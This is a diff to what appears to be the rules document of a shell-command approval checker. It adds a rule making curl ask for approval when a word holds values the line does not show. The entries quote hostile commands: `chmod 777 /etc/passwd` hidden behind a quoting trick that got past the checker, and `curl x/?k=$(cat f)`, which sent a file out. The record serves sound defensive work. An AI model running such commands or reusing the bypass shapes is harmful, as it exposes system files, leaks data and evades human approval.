@@ -1595,3 +1595,9 @@ substitution starts its own quoting and its own heredocs. In the second, a `$(..
 body is judged too. Neither reading may be dropped: each catches lines the other misses.
 **Why:** `echo $(echo ')') ; chmod 777 /etc/passwd` ran without a tick (sandbox, 2026-12-27). Residual: `case` patterns.
 **Guarded by:** `tests/test_shell_shapes.py::test_a_line_that_got_past_torra_asks`, `test_a_planted_command_asks_in_every_shape`, `test_an_ordinary_line_with_the_same_constructs_does_not_ask`
+
+### 2.103 curl asks for a value the line does not show
+
+**Rule:** A curl word may hold what is written in the line, `date` or `$RANDOM`. Any other `$(...)`, `read`, glob, xargs or unset variable asks.
+**Why:** `curl x/?k=$(cat f)` sent a file (2026-12-27).
+**Guarded by:** `tests/test_curl_sends.py::test_curl_with_a_value_the_line_does_not_show_asks`, `test_curl_with_only_what_the_line_shows_runs_without_a_tick`
